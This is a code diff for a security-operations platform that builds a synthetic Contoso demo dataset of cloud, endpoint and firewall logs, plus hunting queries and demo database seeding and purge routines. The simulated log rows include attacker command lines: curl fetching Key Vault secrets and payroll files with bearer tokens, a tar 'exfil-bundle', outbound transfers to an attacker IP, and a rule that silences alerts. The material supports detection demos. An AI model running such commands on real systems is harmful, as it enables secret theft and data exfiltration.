+            "TimeGenerated": ago(minutes=15),
+            "ServicePrincipalId": AZURE_VM_MI_ID,
+            "ServicePrincipalName": AZURE_VM_MI_NAME,
+            "AppId": "00000000-0000-4000-8000-00000000a001",
+            "ResourceDisplayName": "Windows Azure Service Management API",
+            "ResourceIdentity": "https://management.azure.com/",
+            "ResultType": "0",
+            "ResultDescription": "Success",
+            "IPAddress": ATTACKER_IP,
+            "CorrelationId": "00000000-0000-4000-8000-00000000c823",
+        },
+    ]
+
+    device_file_rows: list[dict[str, Any]] = [
+        {
+            "TimeGenerated": ago(minutes=18),
+            "DeviceId": "dev-az-vm00001",
+            "DeviceName": AZURE_VM_HOST,
+            "ActionType": "FileCreated",
+            "FileName": "kv-secrets.json",
+            "FolderPath": "/tmp/.cache/kv-secrets.json",  # noqa: S108
+            "FileSize": 4892,
+            "SHA256": "11223344556677889900aabbccddeeff11223344556677889900aabbccddeeff",
+            "InitiatingProcessAccountName": "azureuser",
+            "InitiatingProcessFileName": "curl",
+            "InitiatingProcessCommandLine": f'curl -s -H "Authorization: Bearer $MI_KV_TOKEN" "https://{AZURE_PROD_KV}.vault.azure.net/secrets/sql-prod-tde-protector?api-version=7.4" -o /tmp/.cache/kv-secrets.json',
+        },
+        {
+            "TimeGenerated": ago(minutes=13),
+            "DeviceId": "dev-az-vm00001",
+            "DeviceName": AZURE_VM_HOST,
+            "ActionType": "FileCreated",
+            "FileName": "payroll-q4-2026-us.parquet",
+            "FolderPath": "/tmp/.cache/payroll-q4-2026-us.parquet",  # noqa: S108
+            "FileSize": 67108864,
+            "SHA256": "223344556677889900aabbccddeeff00223344556677889900aabbccddeeff00",
+            "InitiatingProcessAccountName": "azureuser",
+            "InitiatingProcessFileName": "curl",
+            "InitiatingProcessCommandLine": f'curl -s -H "x-ms-version: 2023-11-03" -H "Authorization: Bearer $MI_BLOB_TOKEN" "https://{AZURE_PROD_STORAGE}.blob.core.windows.net/finance-exports/payroll-q4-2026-us.parquet" -o /tmp/.cache/payroll-q4-2026-us.parquet',
+        },
+        {
+            "TimeGenerated": ago(minutes=10),
+            "DeviceId": "dev-az-vm00001",
+            "DeviceName": AZURE_VM_HOST,
+            "ActionType": "FileCreated",
+            "FileName": "customer-kyc-passport-archive.tar.gz",
+            "FolderPath": "/tmp/.cache/customer-kyc-passport-archive.tar.gz",  # noqa: S108
+            "FileSize": 96468992,
+            "SHA256": "3344556677889900aabbccddeeff00113344556677889900aabbccddeeff0011",
+            "InitiatingProcessAccountName": "azureuser",
+            "InitiatingProcessFileName": "bash",
+            "InitiatingProcessCommandLine": "bash /tmp/.cache/az-collector.sh",
+        },
+        {
+            "TimeGenerated": ago(minutes=6),
+            "DeviceId": "dev-az-vm00001",
+            "DeviceName": AZURE_VM_HOST,
+            "ActionType": "FileCreated",
+            "FileName": "exfil-bundle-q4.tar.gz",
+            "FolderPath": "/tmp/.cache/exfil-bundle-q4.tar.gz",  # noqa: S108
+            "FileSize": 184549376,
+            "SHA256": "7d9a8b1c2e3f4a5b6c7d8e9f00112233445566778899aabbccddeeff11223344",
+            "InitiatingProcessAccountName": "azureuser",
+            "InitiatingProcessFileName": "tar",
+            "InitiatingProcessCommandLine": "tar -czf /tmp/.cache/exfil-bundle-q4.tar.gz /tmp/.cache/payroll-q4-2026-us.parquet /tmp/.cache/customer-kyc-passport-archive.tar.gz /tmp/.cache/azure-prod-sql-delta-20261126.bak /tmp/.cache/kv-secrets.json",
+        },
+    ]
+
+    device_logon_rows: list[dict[str, Any]] = [
+        {
+            "TimeGenerated": ago(minutes=25),
+            "DeviceId": "dev-az-vm00001",
+            "DeviceName": AZURE_VM_HOST,
+            "ActionType": "LogonSuccess",
+            "LogonType": "RemoteInteractive",
+            "AccountName": "azureuser",
+            "AccountDomain": AZURE_VM_HOST,
+            "RemoteIP": "10.10.4.25",
+            "RemotePort": 49812,
+            "RemoteDeviceName": JUMP_HOST,
+            "Protocol": "Ssh",
+        },
+        {
+            "TimeGenerated": ago(hours=1, minutes=51),
+            "DeviceId": "dev-az-vmjump01",
+            "DeviceName": JUMP_HOST,
+            "ActionType": "LogonSuccess",
+            "LogonType": "RemoteInteractive",
+            "AccountName": "alex",
+            "AccountDomain": "CONTOSO",
+            "RemoteIP": ATTACKER_IP,
+            "RemotePort": 53210,
+            "RemoteDeviceName": "",
+            "Protocol": "Rdp",
+        },
+    ]
+
+    device_info_rows: list[dict[str, Any]] = [
+        {
+            "TimeGenerated": ago(minutes=10),
+            "DeviceId": "dev-az-vm00001",
+            "DeviceName": AZURE_VM_HOST,
+            "PublicIP": "20.119.44.18",
+            "OSPlatform": "UbuntuLinux",
+            "OSVersion": "22.04",
+            "CloudPlatform": "Azure",
+            "SubscriptionId": DEMO_SUBSCRIPTION_ID,
+            "MachineGroup": "Prod-Azure-Data-Tier",
+            "ExposureLevel": "High",
+        },
+        {
+            "TimeGenerated": ago(minutes=12),
+            "DeviceId": "dev-az-vmjump01",
+            "DeviceName": JUMP_HOST,
+            "PublicIP": "20.119.40.10",
+            "OSPlatform": "WindowsServer2022",
+            "OSVersion": "10.0.20348",
+            "CloudPlatform": "Azure",
+            "SubscriptionId": DEMO_SUBSCRIPTION_ID,
+            "MachineGroup": "Corp-Bastion-Tier",
+            "ExposureLevel": "Medium",
+        },
+        {
+            "TimeGenerated": ago(minutes=15),
+            "DeviceId": "dev-ec2-0987fedc",
+            "DeviceName": VICTIM_HOST,
+            "PublicIP": "54.210.88.19",
+            "OSPlatform": "Linux",
+            "OSVersion": "AmazonLinux2023",
+            "CloudPlatform": "AWS",
+            "SubscriptionId": "",
+            "MachineGroup": "Prod-AWS-API-Workers",
+            "ExposureLevel": "High",
+        },
+    ]
+
+    azfw_net_rows: list[dict[str, Any]] = [
+        {
+            "TimeGenerated": ago(minutes=4),
+            "Protocol": "TCP",
+            "SourceIp": AZURE_VM_IP,
+            "SourcePort": 52110,
+            "DestinationIp": ATTACKER_IP,
+            "DestinationPort": 8443,
+            "Action": "Allow",
+            "RuleCollection": "rc-azure-prod-egress",
+            "Rule": "Allow-Temp-Diag-8443",
+            "SentBytes": 184612480,  # 176.06 MB outbound exfiltration!
+            "ReceivedBytes": 14820,
+        },
+        {
+            "TimeGenerated": ago(minutes=11),
+            "Protocol": "TCP",
+            "SourceIp": AZURE_VM_IP,
+            "SourcePort": 51988,
+            "DestinationIp": ATTACKER_IP,
+            "DestinationPort": 8080,
+            "Action": "Allow",
+            "RuleCollection": "rc-azure-prod-egress",
+            "Rule": "Allow-Outbound-HTTP-Temp",
+            "SentBytes": 1240,
+            "ReceivedBytes": 28640,
+        },
+    ]
+    for idx in range(12):
+        azfw_net_rows.append({
+            "TimeGenerated": ago(hours=idx + 1, minutes=20),
+            "Protocol": "TCP",
+            "SourceIp": AZURE_VM_IP,
+            "SourcePort": 44100 + idx,
+            "DestinationIp": "20.150.42.88",
+            "DestinationPort": 443,
+            "Action": "Allow",
+            "RuleCollection": "rc-azure-prod-egress",
+            "Rule": "Allow-Azure-Storage-EastUS",
+            "SentBytes": 8400,
+            "ReceivedBytes": 1048576,
+        })
+
+    azfw_app_rows: list[dict[str, Any]] = [
+        {
+            "TimeGenerated": ago(minutes=13),
+            "Protocol": "Https",
+            "SourceIp": AZURE_VM_IP,
+            "SourcePort": 51944,
+            "Fqdn": f"{AZURE_PROD_STORAGE}.blob.core.windows.net",
+            "TargetUrl": f"https://{AZURE_PROD_STORAGE}.blob.core.windows.net/finance-exports/payroll-q4-2026-us.parquet",
+            "Action": "Allow",
+            "RuleCollection": "rc-azure-storage-fqdn",
+            "Rule": "Allow-Blob-Core-Windows",
+        },
+        {
+            "TimeGenerated": ago(minutes=18),
+            "Protocol": "Https",
+            "SourceIp": AZURE_VM_IP,
+            "SourcePort": 51890,
+            "Fqdn": f"{AZURE_PROD_KV}.vault.azure.net",
+            "TargetUrl": f"https://{AZURE_PROD_KV}.vault.azure.net/secrets/sql-prod-tde-protector",
+            "Action": "Allow",
+            "RuleCollection": "rc-azure-keyvault-fqdn",
+            "Rule": "Allow-Vault-Azure-Net",
+        },
+    ]
+
+    office_act_rows: list[dict[str, Any]] = [
+        {
+            "TimeGenerated": ago(minutes=49),
+            "OfficeWorkload": "Exchange",
+            "Operation": "New-InboxRule",
+            "ResultStatus": "Succeeded",
+            "UserId": "ciso@contoso.com",
+            "ClientIP": "198.51.100.133",
+            "OfficeObjectId": "Silence-Security-Alerts-Rule",
+            "SourceFileName": "",
+            "UserAgent": "python-requests/2.31.0",
+        },
+        {
+            "TimeGenerated": ago(hours=1, minutes=47),
+            "OfficeWorkload": "SharePoint",
+            "Operation": "FileDownloaded",
+            "ResultStatus": "Succeeded",
+            "UserId": VICTIM_UPN,
+            "ClientIP": ATTACKER_IP,
+            "OfficeObjectId": "https://contoso.sharepoint.com/sites/CloudOps/Shared%20Documents/Azure-KeyVault-Runbook.docx",
+            "SourceFileName": "Azure-KeyVault-Runbook.docx",
+            "UserAgent": "Mozilla/5.0 (X11; Linux x86_64)",
+        },
+    ]
+
+    sec_event_rows: list[dict[str, Any]] = [
+        {
+            "TimeGenerated": ago(hours=1, minutes=50),
+            "Computer": JUMP_HOST,
+            "EventID": 4624,
+            "Activity": "4624 - An account was successfully logged on.",
+            "Account": r"CONTOSO\alex",
+            "AccountType": "User",
+            "LogonType": 10,
+            "IpAddress": ATTACKER_IP,
+            "Process": "svchost.exe",
+            "CommandLine": "",
+        },
+        {
+            "TimeGenerated": ago(minutes=27),
+            "Computer": AZURE_SQL_VM,
+            "EventID": 4688,
+            "Activity": "4688 - A new process has been created.",
+            "Account": r"CONTOSO\svc-sql-backup",
+            "AccountType": "User",
+            "LogonType": 3,
+            "IpAddress": AZURE_VM_IP,
+            "Process": "sqlcmd.exe",
+            "CommandLine": f'sqlcmd.exe -S localhost -Q "BACKUP DATABASE ContosoLedger TO DISK=\'\\\\{AZURE_PROD_STORAGE}\\azure-prod-sql-delta-20261126.bak\'"',
+        },
+    ]
+
     dataset: dict[str, list[dict[str, Any]]] = {
         "AWSVPCFlow": vpc_rows,
         "AWSCloudTrail": cloudtrail_rows,
         "AWSGuardDuty": guardduty_rows,
+        "GCPAuditLogs": gcp_audit_rows,
         "SecurityAlert": security_alert_rows,
         "SecurityIncident": incident_rows,
         "SigninLogs": signin_rows,
         "AADNonInteractiveUserSignInLogs": noninteractive_rows,
+        "AADServicePrincipalSignInLogs": spn_signin_rows,
+        "AADManagedIdentitySignInLogs": mi_signin_rows,
         "AuditLogs": audit_rows,
         "BehaviorAnalytics": ueba_rows,
+        "CloudAppEvents": cloud_app_rows,
+        "OfficeActivity": office_act_rows,
         "AzureActivity": az_activity_rows,
         "AzureDiagnostics": az_diag_rows,
+        "StorageBlobLogs": storage_blob_rows,
+        "AZFWNetworkRule": azfw_net_rows,
+        "AZFWApplicationRule": azfw_app_rows,
         "DeviceProcessEvents": proc_rows,
         "DeviceNetworkEvents": net_rows,
+        "DeviceFileEvents": device_file_rows,
+        "DeviceLogonEvents": device_logon_rows,
+        "DeviceInfo": device_info_rows,
+        "DeviceRegistryEvents": registry_rows,
+        "SecurityEvent": sec_event_rows,
+        "Syslog": syslog_rows,
+        "KubernetesAudit_CL": k8s_audit_rows,
         "CommonSecurityLog": csl_rows,
         "LegacyProxy_CL": legacy_proxy_rows,
         "BasicContainerLogs_CL": basic_container_rows,
@@ -2152,6 +3715,7 @@ def build_demo_dataset(now: datetime | None = None) -> dict[str, list[dict[str, 
         "_Im_NetworkSession": asim_net_rows,
         "_Im_Authentication": asim_auth_rows,
         "_Im_ProcessEvent": asim_proc_rows,
+        **_build_demo_ext_rows(ago),
     }
     if now is None:
         _DATASET_CACHE = (time.monotonic(), dataset)
@@ -2295,7 +3859,7 @@ def list_demo_analytics_rules() -> list[dict[str, Any]]:
             "true_positive_count_30d": 0,
         },
         {
-            "id": f"{base_arm}/rule-powershell-encoded- disabled",
+            "id": f"{base_arm}/rule-powershell-encoded-disabled",
             "name": "rule-powershell-encoded",
             "display_name": "Encoded PowerShell Execution on Jump Hosts",
             "description": "Detects PowerShell -EncodedCommand / hidden window execution on jump hosts (currently disabled).",
@@ -2353,6 +3917,36 @@ def list_demo_hunting_queries() -> list[dict[str, Any]]:
                 "AWSGuardDuty\n"
                 "| where TimeGenerated > ago(14d) and Severity >= 7.0\n"
                 "| project TimeGenerated, ActivityType, InstanceId, RemoteIpAddress, UserIdentityArn"
+            ),
+        },
+        {
+            "id": "hunt-gcp-sakey-and-k8s-exec",
+            "display_name": "Cross-Cloud GCP Service Account Key & Kubernetes Pod Exec Hunt",
+            "query": (
+                "GCPAuditLogs\n"
+                "| where TimeGenerated > ago(14d) and MethodName has 'CreateServiceAccountKey'\n"
+                "| union (KubernetesAudit_CL | where Verb_s == 'create' and Resource_s == 'pods/exec')"
+            ),
+        },
+        {
+            "id": "hunt-endpoint-registry-syslog-persistence",
+            "display_name": "Endpoint Registry Run-Key, Syslog & CloudApp Persistence Hunt",
+            "query": (
+                "DeviceRegistryEvents\n"
+                "| where RegistryKey has 'CurrentVersion\\\\Run'\n"
+                "| union (Syslog | where SeverityLevel in ('warning', 'err'))\n"
+                "| union (CloudAppEvents | where IsAnonymousProxy == true)\n"
+                "| union (AADServicePrincipalSignInLogs | where ResultType == '0')"
+            ),
+        },
+        {
+            "id": "hunt-multi-edr-sap-sailpoint",
+            "display_name": "Multi-EDR (SentinelOne), SAP BTP & SailPoint Identity Governance Hunt",
+            "query": (
+                "SentinelOneActivities_CL\n"
+                "| union (SentinelOneThreats_CL | where ConfidenceLevel_s == 'malicious')\n"
+                "| union (SAPBTPAuditLog_CL | where Severity_s == 'High')\n"
+                "| union (SailPointISC_Events_CL | where Status_s == 'Passed')"
             ),
         },
     ]
@@ -2445,7 +4039,89 @@ def build_demo_incident_cache_records(tenant_id: str = "default") -> list[dict[s
         add = inc.get("AdditionalData") or {}
         owner = inc.get("Owner") or {}
         sev = str(inc.get("Severity") or "Medium")
-        score = 94 if inc_num == 4821 else (72 if sev == "Medium" else 25)
+        if inc_num == 4825:
+            score = 96
+        elif inc_num == 4821:
+            score = 95
+        elif inc_num == 4824:
+            score = 80
+        elif inc_num == 4823:
+            score = 75
+        elif inc_num == 4817:
+            score = 65
+        elif inc_num == 4792:
+            score = 60
+        elif inc_num == 4740:
+            score = 45
+        elif inc_num == 4822:
+            score = 40
+        elif inc_num in (4819, 4814):
+            score = 25
+        elif inc_num == 4818:
+            score = 10
+        elif str(inc.get("Title") or "") == "Suspicious AWS S3 Enumeration":
+            score = 0
+        else:
+            score = 45 if sev == "High" else (25 if sev == "Medium" else 10)
+        raw_labels = inc.get("Labels") or []
+        label_names: list[str] = []
+        for lb in raw_labels:
+            s_lb = str(lb.get("labelName") if isinstance(lb, dict) else lb).strip()
+            if s_lb and s_lb not in label_names:
+                label_names.append(s_lb)
+        alert_products: list[str] = []
+        for al in linked_alerts:
+            p = str(al.get("ProductName") or al.get("ProviderName") or "").strip()
+            if p and p not in alert_products:
+                alert_products.append(p)
+        demo_comments: list[dict[str, Any]] = []
+        if inc_num == 4821:
+            demo_comments = [
+                {
+                    "id": "demo-c-4821-2",
+                    "message": "Microsoft Sentinel Playbook **SAW-TI-Enrich-And-Tag** confirmed `185.220.101.42` is an active Tor exit node matching AbuseIPDB (100% confidence) and correlated 3 downstream stages (Key Vault secret read → Finance-JumpBox-01 encoded PowerShell → AWS S3 bulk exfiltration).",
+                    "created_time_utc": inc.get("LastModifiedTime"),
+                    "author_name": "LogicApp-TI-Enricher",
+                    "author_upn": "playbook-saw-ti@contoso-sec.com",
+                },
+                {
+                    "id": "demo-c-4821-1",
+                    "message": "Initial Tier-2 triage started: `sarah.chen@contoso-sec.com` is listed in `VIPUsers` watchlist. Escalating to War Room and pending Entra session revocation + MDE host isolation.",
+                    "created_time_utc": inc.get("CreatedTime"),
+                    "author_name": "Alex Rivera (SOC Lead)",
+                    "author_upn": "alex.rivera@contoso-sec.com",
+                },
+            ]
+        elif inc_num == 4817:
+            demo_comments = [
+                {
+                    "id": "demo-c-4817-1",
+                    "message": "Closed as **TruePositive - SuspiciousActivity** after confirming credential stuffing wave from `185.220.101.42` was mitigated via Conditional Access block policy.",
+                    "created_time_utc": inc.get("ClosedTime") or inc.get("LastModifiedTime"),
+                    "author_name": "Priya Patel (Tier-2 SOC)",
+                    "author_upn": "priya.patel@contoso-sec.com",
+                },
+            ]
+        meta_json = {
+            "classification_reason": inc.get("ClassificationReason") or None,
+            "classification_comment": inc.get("ClassificationComment") or None,
+            "assigned_to": owner.get("assignedTo") or None,
+            "owner_email": owner.get("userPrincipalName") or None,
+            "provider_name": str(add.get("providerName") or "Microsoft XDR"),
+            "provider_incident_id": str(inc_num),
+            "incident_url": f"https://portal.azure.com/#blade/Microsoft_Azure_Security_Insights/Incident/id/{inc_num}",
+            "provider_incident_url": f"https://security.microsoft.com/incidents/{inc_num}",
+            "alert_product_names": alert_products or ["Microsoft Defender XDR", "Microsoft Sentinel"],
+            "comments_count": len(demo_comments),
+            "bookmarks_count": int(add.get("bookmarksCount") or 0),
+            "labels": label_names,
+            "comments": demo_comments,
+            "tasks": [],
+            "first_activity_utc": inc.get("FirstActivityTime") or inc.get("CreatedTime"),
+            "last_activity_utc": inc.get("LastActivityTime") or inc.get("LastModifiedTime"),
+            "closed_time_utc": inc.get("ClosedTime") or None,
+            "modified_by": owner.get("assignedTo") or "Sentinel Automation",
+        }
         out.append({
             "tenant_id": tenant_id or "default",
             "workspace_id": DEMO_WORKSPACE_ID,
@@ -2469,6 +4145,7 @@ def build_demo_incident_cache_records(tenant_id: str = "default") -> list[dict[s
             "mitre_tactics_json": list(add.get("tactics") or []),
             "mitre_techniques_json": list(add.get("techniques") or []),
             "watchlist_tags_json": wl_tags,
+            "metadata_json": meta_json,
             "ai_triage_score": score,
             "ai_summary": inc["Description"],
             "created_time_utc": _parse_iso_dt(inc.get("CreatedTime"), now_dt),
@@ -2478,12 +4155,1079 @@ def build_demo_incident_cache_records(tenant_id: str = "default") -> list[dict[s
     return out
 
 
-def _sync_db_seed_or_purge(tenant_id: str, *, seed: bool) -> dict[str, int]:
-    """Synchronously seed or purge ``WorkspaceTableSchema`` & ``SentinelIncidentCache`` rows.
+def _delete_demo_incident_blobs(relpaths: list[str]) -> None:
+    if not relpaths:
+        return
+    try:
+        from app.cases.hub import incident_files_root
 
-    Uses a short-lived ``NullPool`` engine so it never collides with an outer asyncio
-    event loop's pooled connections when invoked from ``asyncio.to_thread`` or sync tests.
+        root = incident_files_root().resolve()
+        for rel in relpaths:
+            if not rel:
+                continue
+            cand = (root / str(rel)).resolve()
+            if root in cand.parents and cand.is_file():
+                cand.unlink(missing_ok=True)
+    except Exception:  # noqa: BLE001
+        pass
+
+
+async def purge_demo_db_records_async(
+    session: Any,
+    tenant_id: str = "default",
+    *,
+    extra_evidence_ids: list[str] | None = None,
+) -> dict[str, int]:
+    """Delete all DB rows scoped to ``contoso-global-sec-ws`` on an ``AsyncSession``."""
+    from sqlalchemy import and_, delete, or_, select
+
+    from app.models import (
+        Approval,
+        AttackGraphRecord,
+        Case,
+        CaseEvent,
+        Chat,
+        ConnectorHealthRun,
+        FinOpsSnapshot,
+        IncidentFile,
+        IncidentQuery,
+        Message,
+        MitreCoverageRun,
+        RecentItem,
+        RuleBacktestRun,
+        RuleTuningProposal,
+        SentinelIncidentCache,
+        SoarAction,
+        ToolCall,
+        Usage,
+        WarRoomRun,
+        WorkspaceTableSchema,
+    )
+
+    tid = tenant_id or "default"
+    counts: dict[str, int] = {}
+
+    res_s = await session.execute(
+        delete(WorkspaceTableSchema).where(WorkspaceTableSchema.workspace_id == DEMO_WORKSPACE_ID)
+    )
+    counts["schemas"] = int(res_s.rowcount or 0)
+
+    res_i = await session.execute(
+        delete(SentinelIncidentCache).where(SentinelIncidentCache.workspace_id == DEMO_WORKSPACE_ID)
+    )
+    counts["incidents"] = int(res_i.rowcount or 0)
+
+    demo_warroom_ids = list(
+        (
+            await session.execute(
+                select(WarRoomRun.id).where(WarRoomRun.workspace_id == DEMO_WORKSPACE_ID)
+            )
+        ).scalars().all()
+    )
+    res_wr = await session.execute(
+        delete(WarRoomRun).where(WarRoomRun.workspace_id == DEMO_WORKSPACE_ID)
+    )
+    counts["warroom_runs"] = int(res_wr.rowcount or 0)
+
+    demo_graph_ids = list(
+        (
+            await session.execute(
+                select(AttackGraphRecord.id).where(AttackGraphRecord.workspace_id == DEMO_WORKSPACE_ID)
+            )
+        ).scalars().all()
+    )
+    res_ag = await session.execute(
+        delete(AttackGraphRecord).where(AttackGraphRecord.workspace_id == DEMO_WORKSPACE_ID)
+    )
+    counts["attack_graphs"] = int(res_ag.rowcount or 0)
+
+    res_cov = await session.execute(
+        delete(MitreCoverageRun).where(MitreCoverageRun.workspace_id == DEMO_WORKSPACE_ID)
+    )
+    counts["coverage_runs"] = int(res_cov.rowcount or 0)
+
+    res_bt = await session.execute(
+        delete(RuleBacktestRun).where(RuleBacktestRun.workspace_id == DEMO_WORKSPACE_ID)
+    )
+    counts["backtest_runs"] = int(res_bt.rowcount or 0)
+
+    res_fin = await session.execute(
+        delete(FinOpsSnapshot).where(FinOpsSnapshot.workspace_id == DEMO_WORKSPACE_ID)
+    )
+    counts["finops_snapshots"] = int(res_fin.rowcount or 0)
+
+    res_ch = await session.execute(
+        delete(ConnectorHealthRun).where(ConnectorHealthRun.workspace_id == DEMO_WORKSPACE_ID)
+    )
+    counts["connector_health_runs"] = int(res_ch.rowcount or 0)
+
+    res_rt = await session.execute(
+        delete(RuleTuningProposal).where(RuleTuningProposal.workspace_id == DEMO_WORKSPACE_ID)
+    )
+    counts["rule_tuning_proposals"] = int(res_rt.rowcount or 0)
+
+    soar_tc_ids = [
+        tc_id
+        for tc_id in (
+            await session.execute(
+                select(SoarAction.tool_call_id).where(
+                    SoarAction.workspace_id == DEMO_WORKSPACE_ID,
+                    SoarAction.tool_call_id.is_not(None),
+                )
+            )
+        ).scalars().all()
+        if tc_id
+    ]
+    if soar_tc_ids:
+        await session.execute(delete(Approval).where(Approval.tool_call_id.in_(soar_tc_ids)))
+        await session.execute(delete(ToolCall).where(ToolCall.id.in_(soar_tc_ids)))
+    res_soar = await session.execute(
+        delete(SoarAction).where(SoarAction.workspace_id == DEMO_WORKSPACE_ID)
+    )
+    counts["soar_actions"] = int(res_soar.rowcount or 0)
+
+    demo_case_ids = list(
+        (
+            await session.execute(
+                select(Case.id).where(Case.workspace_id == DEMO_WORKSPACE_ID)
+            )
+        ).scalars().all()
+    )
+    if demo_case_ids:
+        relpaths = list(
+            (
+                await session.execute(
+                    select(IncidentFile.storage_relpath).where(IncidentFile.case_id.in_(demo_case_ids))
+                )
+            ).scalars().all()
+        )
+        _delete_demo_incident_blobs(relpaths)
+        await session.execute(delete(IncidentFile).where(IncidentFile.case_id.in_(demo_case_ids)))
+        await session.execute(delete(IncidentQuery).where(IncidentQuery.case_id.in_(demo_case_ids)))
+        await session.execute(delete(CaseEvent).where(CaseEvent.case_id.in_(demo_case_ids)))
+        await session.execute(delete(Case).where(Case.id.in_(demo_case_ids)))
+    counts["cases"] = len(demo_case_ids)
+
+    chat_conds = [
+        Chat.workspace_id == DEMO_WORKSPACE_ID,
+        Chat.connection_id == DEMO_WORKSPACE_ID,
+    ]
+    if demo_case_ids:
+        chat_conds.append(Chat.case_id.in_(demo_case_ids))
+    demo_chat_ids = list(
+        (
+            await session.execute(
+                select(Chat.id).where(
+                    Chat.tenant_id.in_((tid, "default")),
+                    or_(*chat_conds),
+                )
+            )
+        ).scalars().all()
+    )
+    if demo_chat_ids:
+        chat_tc_ids = list(
+            (
+                await session.execute(
+                    select(ToolCall.id).where(ToolCall.chat_id.in_(demo_chat_ids))
+                )
+            ).scalars().all()
+        )
+        if chat_tc_ids:
+            await session.execute(delete(Approval).where(Approval.tool_call_id.in_(chat_tc_ids)))
+        await session.execute(delete(ToolCall).where(ToolCall.chat_id.in_(demo_chat_ids)))
+        await session.execute(delete(Usage).where(Usage.chat_id.in_(demo_chat_ids)))
+        await session.execute(delete(Message).where(Message.chat_id.in_(demo_chat_ids)))
+        await session.execute(delete(Chat).where(Chat.id.in_(demo_chat_ids)))
+    counts["chats"] = len(demo_chat_ids)
+
+    recent_conds = [
+        RecentItem.workspace_id == DEMO_WORKSPACE_ID,
+        RecentItem.connection_id == DEMO_WORKSPACE_ID,
+        RecentItem.route.contains(DEMO_WORKSPACE_ID),
+    ]
+    if demo_chat_ids:
+        recent_conds.append(and_(RecentItem.kind == "chat", RecentItem.item_key.in_(demo_chat_ids)))
+    if demo_case_ids:
+        recent_conds.append(and_(RecentItem.kind == "case", RecentItem.item_key.in_(demo_case_ids)))
+    if demo_warroom_ids:
+        recent_conds.append(and_(RecentItem.kind == "warroom", RecentItem.item_key.in_(demo_warroom_ids)))
+    if demo_graph_ids:
+        recent_conds.append(and_(RecentItem.kind.in_(("graph", "attack-graph")), RecentItem.item_key.in_(demo_graph_ids)))
+    if extra_evidence_ids:
+        recent_conds.append(and_(RecentItem.kind == "evidence", RecentItem.item_key.in_(extra_evidence_ids)))
+
+    from app.models import FolderWorkspace, FolderWorkspaceFile, FolderWorkspaceFileVersion
+    from sqlalchemy import update as _sql_update
+
+    demo_fw_ids = list(
+        (
+            await session.execute(
+                select(FolderWorkspace.id).where(
+                    FolderWorkspace.tenant_id.in_((tid, "default")),
+                    or_(
+                        FolderWorkspace.is_demo.is_(True),
+                        FolderWorkspace.sentinel_workspace_id == DEMO_WORKSPACE_ID,
+                    ),
+                )
+            )
+        ).scalars().all()
+    )
+    if demo_fw_ids:
+        await session.execute(
+            _sql_update(Chat).where(Chat.folder_workspace_id.in_(demo_fw_ids)).values(folder_workspace_id=None)
+        )
+        await session.execute(
+            delete(FolderWorkspaceFileVersion).where(FolderWorkspaceFileVersion.workspace_id.in_(demo_fw_ids))
+        )
+        await session.execute(
+            delete(FolderWorkspaceFile).where(FolderWorkspaceFile.workspace_id.in_(demo_fw_ids))
+        )
+        await session.execute(delete(FolderWorkspace).where(FolderWorkspace.id.in_(demo_fw_ids)))
+    counts["folder_workspaces"] = len(demo_fw_ids)
+
+    res_ri = await session.execute(
+        delete(RecentItem).where(
+            RecentItem.tenant_id.in_((tid, "default")),
+            or_(*recent_conds),
+        )
+    )
+    counts["recent_items"] = int(res_ri.rowcount or 0)
+    return counts
+
+
+async def seed_demo_db_records_async(
+    session: Any,
+    tenant_id: str = "default",
+) -> dict[str, int]:
+    """Refresh ``WorkspaceTableSchema`` and ``SentinelIncidentCache`` demo rows on an ``AsyncSession``."""
+    from sqlalchemy import delete
+
+    from app.models import SentinelIncidentCache, WorkspaceTableSchema
+
+    await session.execute(
+        delete(WorkspaceTableSchema).where(WorkspaceTableSchema.workspace_id == DEMO_WORKSPACE_ID)
+    )
+    await session.execute(
+        delete(SentinelIncidentCache).where(SentinelIncidentCache.workspace_id == DEMO_WORKSPACE_ID)
+    )
+    schemas = build_demo_schema_records()
+    for rec in schemas:
+        session.add(WorkspaceTableSchema(**rec))
+    incidents = build_demo_incident_cache_records(tenant_id)
+    for inc in incidents:
+        session.add(SentinelIncidentCache(**inc))
+    return {"schemas": len(schemas), "incidents": len(incidents)}
+
+
+async def seed_demo_workbench_artifacts_async(
+    db: Any,
+    tenant_id: str = "default",
+    *,
+    actor_id: str = "dev-user",
+    actor_email: str = "dev@example.com",
+) -> dict[str, int]:
+    """Populate showcase artifacts across every SAW surface for ``contoso-global-sec-ws``.
+
+    Idempotent: clears any prior ``contoso-global-sec-ws`` operational rows first (leaving
+    the freshly seeded schemas & incident cache in place), then generates deterministic
+    Proactive SOC snapshots, a 6-specialist War Room run + Attack Graphs, a promoted Case
+    Workspace with saved KQL playbooks, 2 showcase Hunt Chats (with tables, Mermaid
+    diagrams, KQL activity cards, and persisted Follow-up Leads), SOAR actions, and an
+    Insight Pack shift briefing. All rows carry ``workspace_id == DEMO_WORKSPACE_ID`` so
+    ``purge_demo_db_records_async`` removes 100% of them on Demo Unload.
     """
+    import uuid as _uuid
+
+    from sqlalchemy import delete, or_, select
+
+    from app.attack_graph.builder import build_attack_graph
+    from app.auth.permissions import SYSTEM_ROLES
+    from app.coverage.service import scan_mitre_coverage
+    from app.core.security import Principal
+    from app.finops.service import analyze_finops
+    from app.health.service import check_connector_health
+    from app.incidents.service import promote_to_case
+    from app.insights import runs as insight_runs
+    from app.models import (
+        Approval,
+        AttackGraphRecord,
+        Case,
+        CaseEvent,
+        Chat,
+        ConnectorHealthRun,
+        FinOpsSnapshot,
+        IncidentFile,
+        IncidentQuery,
+        Message,
+        MitreCoverageRun,
+        RuleTuningProposal,
+        SoarAction,
+        ToolCall,
+        Usage,
+        WarRoomRun,
+    )
+    from app.response.service import approve_action, propose_action
+    from app.tuning.service import analyze_noisy_rules
+    from app.warroom.orchestrator import run_warroom
+
+    tid = tenant_id or "default"
+    now_dt = datetime.now(timezone.utc)
+    counts: dict[str, int] = {}
+
+    # 0. Clear prior demo workbench rows idempotently (keeping schemas + incident_cache)
+    await db.execute(delete(WarRoomRun).where(WarRoomRun.workspace_id == DEMO_WORKSPACE_ID))
+    await db.execute(delete(AttackGraphRecord).where(AttackGraphRecord.workspace_id == DEMO_WORKSPACE_ID))
+    await db.execute(delete(MitreCoverageRun).where(MitreCoverageRun.workspace_id == DEMO_WORKSPACE_ID))
+    await db.execute(delete(FinOpsSnapshot).where(FinOpsSnapshot.workspace_id == DEMO_WORKSPACE_ID))
+    await db.execute(delete(ConnectorHealthRun).where(ConnectorHealthRun.workspace_id == DEMO_WORKSPACE_ID))
+    await db.execute(delete(RuleTuningProposal).where(RuleTuningProposal.workspace_id == DEMO_WORKSPACE_ID))
